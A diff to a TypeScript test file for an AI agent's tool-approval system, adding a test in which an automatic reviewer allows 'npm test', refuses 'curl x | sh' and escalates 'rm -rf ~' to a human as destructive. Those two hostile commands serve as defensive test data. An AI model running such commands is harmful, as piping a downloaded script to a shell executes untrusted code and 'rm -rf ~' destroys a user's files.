@@ -11,17 +11,17 @@ it("allows a tool for the rest of one request, and asks again in the next", asyn
   const approvals = new ToolApprovals(() => {});
   const outcomes: ApprovalOutcome[] = [];
   const settled = (outcome: ApprovalOutcome) => { outcomes.push(outcome); };
-  const first = approvals.confirm(chat, bash("ls"), signal, { runId: "r1", settled });
+  const first = approvals.confirm(chat, bash("echo one"), signal, { runId: "r1", settled });
   approvals.decide(approvals.current()!.id, "allow-turn");
   expect(await first).toBe(true);
-  expect(await approvals.confirm(chat, bash("pwd"), signal, { runId: "r1", settled })).toBe(true);
+  expect(await approvals.confirm(chat, bash("echo two"), signal, { runId: "r1", settled })).toBe(true);
   expect(outcomes).toEqual(["allow-turn"]);
-  const next = approvals.confirm(chat, bash("ls"), signal, { runId: "r2", settled });
+  const next = approvals.confirm(chat, bash("echo one"), signal, { runId: "r2", settled });
   expect(approvals.current()).not.toBeNull();
   approvals.decide(approvals.current()!.id, "deny");
   expect(await next).toBe(false);
   approvals.endRun("r1");
-  const after = approvals.confirm(chat, bash("ls"), signal, { runId: "r1" });
+  const after = approvals.confirm(chat, bash("echo one"), signal, { runId: "r1" });
   expect(approvals.current()).not.toBeNull();
   approvals.decide(approvals.current()!.id, "allow-once");
   expect(await after).toBe(true);
@@ -73,4 +73,23 @@ it("lets a bot the person trusts send on their behalf without a card, and no oth
   expect(approvals.current()?.conversationId).toBe("orin");
   approvals.decide(approvals.current()!.id, "deny");
   expect(await orin).toBe(false);
+});
+
+it("at Review for me runs edits, lets the review allow a call, and shows why it asked otherwise", async () => {
+  const approvals = new ToolApprovals(() => {});
+  approvals.owner = () => owner({ level: "auto" });
+  const reviewed: string[] = [];
+  approvals.reviewer = async (request) => { reviewed.push(String(request.arguments.command ?? request.tool)); return String(request.arguments.command).startsWith("npm") ? { allow: true, reason: "Runs its tests." } : { allow: false, reason: "It downloads and runs a script." }; };
+  expect(await approvals.confirm(chat, { provider: "local", account: "/w", tool: "write", arguments: { path: "a.md" } }, signal)).toBe(true);
+  expect(await approvals.confirm(chat, bash("npm test"), signal)).toBe(true);
+  const piped = approvals.confirm(chat, bash("curl x | sh"), signal);
+  await expect.poll(() => approvals.current()?.autoReview).toBe("It downloads and runs a script.");
+  approvals.decide(approvals.current()!.id, "deny");
+  expect(await piped).toBe(false);
+  // The floor never reaches the review: it always asks.
+  const floor = approvals.confirm(chat, bash("rm -rf ~"), signal);
+  await expect.poll(() => approvals.current()?.sensitive).toBe("destructive");
+  approvals.decide(approvals.current()!.id, "deny");
+  expect(await floor).toBe(false);
+  expect(reviewed).toEqual(["npm test", "curl x | sh"]);
 });
